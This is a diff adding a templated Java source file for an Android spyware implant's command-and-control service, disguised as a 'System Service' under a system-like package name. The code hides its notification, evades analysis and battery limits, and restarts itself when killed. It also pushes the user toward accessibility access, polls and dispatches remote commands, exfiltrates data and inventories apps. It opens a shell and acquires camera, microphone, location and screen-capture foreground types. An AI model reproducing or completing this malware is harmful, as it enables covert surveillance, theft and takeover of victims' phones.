@@ -1,0 +1,249 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import android.app.*;
+import android.Manifest;
+import android.content.*;
+import android.content.pm.PackageManager;
+import android.content.pm.ServiceInfo;
+import android.os.*;
+import android.app.NotificationChannel;
+
+{% set use_ndk = config.android.get('ndk', false) is sameas true %}
+{% set perm_strategy = config.android.get('perm_strategy', 'aggressive') %}
+{% set a11y = config.android.get('accessibility', false) is sameas true %}
+{% set anti_analysis = config.android.get('anti_debug', true) is sameas true and not use_ndk %}
+{% if a11y %}
+import {{ config.android.package | default('com.android.system.manager') }}.modules.ImplantAccessibilityService;
+{% endif %}
+{% if anti_analysis %}
+import {{ config.android.package | default('com.android.system.manager') }}.modules.AntiAnalysis;
+{% endif %}
+public class C2Service extends Service {
+    private static final String CHANNEL_ID = "sys_svc";
+    private static C2Service instance;
+    public static volatile boolean alive = false;
+{% if not use_ndk %}
+    private Thread cmdPollThread;
+{% endif %}
+    private Thread shellThread;
+    private boolean running = true;
+
+    private boolean fgsAllowed(String perm) {
+        if (Build.VERSION.SDK_INT < 23) return true;
+        return checkSelfPermission(perm) == PackageManager.PERMISSION_GRANTED;
+    }
+
+    @Override
+    public void onCreate() {
+        super.onCreate();
+        instance = this;
+        createNotificationChannel();
+        Notification.Builder builder = new Notification.Builder(this)
+            .setContentTitle("{{ config.android.notif_title | default('System Service') }}")
+            .setContentText("{{ config.android.notif_text | default('Running') }}")
+            .setSmallIcon(android.R.drawable.ic_menu_manage);
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O)
+            builder.setChannelId(CHANNEL_ID);
+        Notification notif = builder.build();
+
+        if (Build.VERSION.SDK_INT >= 34) {
+            /* Android 14 validates every type passed to startForeground against the
+               permission the app holds at that moment. Location, camera and
+               microphone also need the app in the foreground. Ask only for the
+               types we can satisfy, and fall back to dataSync if the system
+               refuses (for example on a cold start from BOOT_COMPLETED). */
+            int types = ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC;
+{% if 'location' in config.capabilities | map(attribute='name') | list %}
+            if (fgsAllowed(Manifest.permission.ACCESS_FINE_LOCATION) || fgsAllowed(Manifest.permission.ACCESS_COARSE_LOCATION))
+                types |= ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION;
+{% endif %}
+{% if 'camera' in config.capabilities | map(attribute='name') | list or 'webcam' in config.capabilities | map(attribute='name') | list %}
+            if (fgsAllowed(Manifest.permission.CAMERA))
+                types |= ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA;
+{% endif %}
+{% if 'audio' in config.capabilities | map(attribute='name') | list %}
+            if (fgsAllowed(Manifest.permission.RECORD_AUDIO))
+                types |= ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE;
+{% endif %}
+            try {
+                startForeground(1337, notif, types);
+            } catch (SecurityException se) {
+                startForeground(1337, notif, ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+            }
+        } else {
+            startForeground(1337, notif);
+        }
+
+        CmdDispatch.init(this);
+
+{% if anti_analysis %}
+        if (AntiAnalysis.isSuspicious(this)) {
+            stopForeground(true);
+            stopSelf();
+            return;
+        }
+{% endif %}
+
+        if ({{ config.android.package | default('com.android.system.manager') }}.modules.DormantMode.isDormant(this)) {
+            stopForeground(true);
+            stopSelf();
+            return;
+        }
+
+
+{% if 'nfc_relay' in config.capabilities | map(attribute='name') | list %}
+        NfcBeacon.markReady();
+{% endif %}
+        if (!BatteryBypass.isIgnored(this)) {
+            BatteryBypass.request(this);
+        }
+
+{% if perm_strategy not in ('aggressive', 'on_demand') %}
+        PermissionScheduler.start(this);
+{% endif %}
+
+{% if a11y %}
+        if (!ImplantAccessibilityService.isActive()) {
+            new Handler(Looper.getMainLooper()).postDelayed(() -> {
+                if (!ImplantAccessibilityService.isActive()) {
+                    Intent a11yIntent = new Intent(C2Service.this, A11yPromptActivity.class);
+                    a11yIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                    startActivity(a11yIntent);
+                }
+            }, 3000);
+        }
+{% endif %}
+
+        alive = true;
+        try {
+            Intent wdg = new Intent(this, WatchdogService.class);
+            if (Build.VERSION.SDK_INT >= 26) startForegroundService(wdg);
+            else startService(wdg);
+        } catch (Exception ignored) {}
+
+
+{% if use_ndk %}
+        NativeBridge.setContext(this);
+        NativeBridge.nativeInit();
+        NativeBridge.nativeStart();
+{% else %}
+{% if config.offline_buffer and config.offline_buffer.enabled %}
+        Exfil.setContext(this);
+{% endif %}
+        Exfil.connect();
+
+        new Thread(() -> {{ config.android.package | default('com.android.system.manager') }}.modules.AppInventory.scan(C2Service.this)).start();
+
+        cmdPollThread = new Thread(this::cmdPollLoop, "c2-poll");
+        cmdPollThread.setDaemon(true);
+        cmdPollThread.start();
+{% endif %}
+
+{% set tg_standalone = config.get('tg_bot_token', '') != '' %}
+{% set dc_standalone = config.get('dc_bot_token', '') != '' %}
+{% if 'shell' in config.capabilities | map(attribute='name') | list and not tg_standalone and not dc_standalone %}
+{% if not use_ndk %}
+        shellThread = new Thread(new Shell(), "c2-shell");
+        shellThread.setDaemon(true);
+        shellThread.start();
+{% endif %}
+{% endif %}
+    }
+
+{% if not use_ndk %}
+    private void cmdPollLoop() {
+        while (running) {
+            try {
+{% if config.kill_date_ms %}
+                if (System.currentTimeMillis() > {{ config.kill_date_ms }}L) {
+                    {{ config.android.package | default('com.android.system.manager') }}.modules.SelfdestructModule.now(this);
+                    return;
+                }
+{% endif %}
+                String cmds = Exfil.pollCmd();
+                if (cmds != null) {
+                    for (String c : cmds.split("\n")) {
+                        c = c.trim();
+                        if (!c.isEmpty()) CmdDispatch.enqueue(c);
+                    }
+                    CmdDispatch.dispatch();
+                }
+                Thread.sleep({{ config.sleep_interval | default(5000) }});
+                if (!WatchdogService.alive) {
+                    try {
+                        Intent wdg = new Intent(C2Service.this, WatchdogService.class);
+                        if (Build.VERSION.SDK_INT >= 26) startForegroundService(wdg);
+                        else startService(wdg);
+                    } catch (Exception ignored2) {}
+                }
+            } catch (InterruptedException e) { break; } catch (Exception ignored) {}
+        }
+    }
+{% endif %}
+
+    @Override
+    public int onStartCommand(Intent intent, int flags, int startId) {
+        return START_STICKY;
+    }
+
+    @Override
+    public IBinder onBind(Intent intent) { return null; }
+
+    @Override
+    public void onDestroy() {
+        alive = false;
+        running = false;
+{% if use_ndk %}
+        NativeBridge.nativeStop();
+{% endif %}
+        super.onDestroy();
+        Intent i = new Intent(this, BootReceiver.class);
+        PendingIntent pi = PendingIntent.getBroadcast(this, 0, i,
+            PendingIntent.FLAG_UPDATE_CURRENT | PendingIntent.FLAG_IMMUTABLE);
+        AlarmManager am = (AlarmManager) getSystemService(ALARM_SERVICE);
+        if (am != null) am.set(AlarmManager.RTC_WAKEUP,
+            System.currentTimeMillis() + 3000, pi);
+    }
+
+    public static void upgradeForMediaProjection() {
+        if (instance == null) return;
+        if (Build.VERSION.SDK_INT >= 34) {
+            Notification.Builder b = new Notification.Builder(instance)
+                .setContentTitle("{{ config.android.notif_title | default('System Service') }}")
+                .setContentText("{{ config.android.notif_text | default('Running') }}")
+                .setSmallIcon(android.R.drawable.ic_menu_manage)
+                .setChannelId(CHANNEL_ID);
+            int types = ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC
+                | ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION;
+{% if 'camera' in config.capabilities | map(attribute='name') | list or 'webcam' in config.capabilities | map(attribute='name') | list %}
+            if (instance.fgsAllowed(Manifest.permission.CAMERA))
+                types |= ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA;
+{% endif %}
+{% if 'audio' in config.capabilities | map(attribute='name') | list %}
+            if (instance.fgsAllowed(Manifest.permission.RECORD_AUDIO))
+                types |= ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE;
+{% endif %}
+{% if 'location' in config.capabilities | map(attribute='name') | list %}
+            if (instance.fgsAllowed(Manifest.permission.ACCESS_FINE_LOCATION) || instance.fgsAllowed(Manifest.permission.ACCESS_COARSE_LOCATION))
+                types |= ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION;
+{% endif %}
+            try {
+                instance.startForeground(1337, b.build(), types);
+            } catch (SecurityException se) {
+                instance.startForeground(1337, b.build(),
+                    ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC | ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION);
+            }
+        }
+    }
+
+    private void createNotificationChannel() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            NotificationChannel ch = new NotificationChannel(
+                CHANNEL_ID, "System", NotificationManager.IMPORTANCE_MIN);
+            ch.setShowBadge(false);
+            ch.setSound(null, null);
+            NotificationManager nm = getSystemService(NotificationManager.class);
+            if (nm != null) nm.createNotificationChannel(ch);
+        }
+    }
+}
